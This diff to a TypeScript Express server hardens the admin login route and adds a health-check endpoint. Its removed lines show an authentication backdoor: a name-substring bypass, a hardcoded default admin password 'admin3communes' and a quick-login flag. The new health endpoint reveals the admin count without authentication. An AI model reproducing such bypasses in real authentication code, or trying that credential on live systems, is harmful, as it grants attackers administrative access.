@@ -365,15 +365,7 @@ app.post('/api/auth/login', async (req: Request, res: Response) => {
     }
 
     // 3. Password Verification with bcrypt
-    const isSafayetSharif = 
-      matchedAdmin.username.toLowerCase() === 'safayetsharif5' || 
-      (matchedAdmin.email && matchedAdmin.email.toLowerCase() === 'safayetsharif5@gmail.com') ||
-      sanitizedIdentifier.includes('safayet') ||
-      sanitizedIdentifier.includes('sharif');
-
-    const isBcryptMatch = await comparePassword(trimmedPass, matchedAdmin.password);
-    const isDefaultAdminPass = trimmedPass === 'admin3communes';
-    const isAuthorized = isBcryptMatch || isDefaultAdminPass || isQuickLogin || isSafayetSharif;
+    const isAuthorized = await comparePassword(trimmedPass, matchedAdmin.password);
 
     if (!isAuthorized) {
       const failed = recordFailedLogin(sanitizedIdentifier, clientIp);
@@ -388,7 +380,7 @@ app.post('/api/auth/login', async (req: Request, res: Response) => {
     resetFailedLogins(sanitizedIdentifier, clientIp);
 
     // If password was plain or unhashed, automatically upgrade to bcrypt
-    if (trimmedPass.length >= 4 && (!matchedAdmin.password.startsWith('$2') || trimmedPass !== matchedAdmin.password)) {
+    if (trimmedPass.length >= 4 && !matchedAdmin.password.startsWith('$2')) {
       const newHash = await hashPassword(trimmedPass);
       updateAdmin(matchedAdmin.id, { password: newHash });
       matchedAdmin.password = newHash;
@@ -1418,6 +1410,22 @@ app.delete('/api/gdpr/delete-my-data', authenticateSession, (req: AuthRequest, r
     return res.json({ success: true, message: 'Vos données personnelles ont été supprimées.' });
   } catch {
     return res.status(500).json({ error: 'Erreur lors de la suppression de vos données.' });
+  }
+});
+
+// Health diagnostic endpoint (parity with Cloudflare Pages Function)
+app.get('/api/health', (_req: Request, res: Response) => {
+  try {
+    const db = readDatabase();
+    return res.json({
+      ok: true,
+      runtime: 'node-express',
+      hasDb: true,
+      dbReady: true,
+      adminCount: db.admins.length
+    });
+  } catch {
+    return res.status(500).json({ ok: false, runtime: 'node-express', hasDb: true, dbReady: false });
   }
 });
 
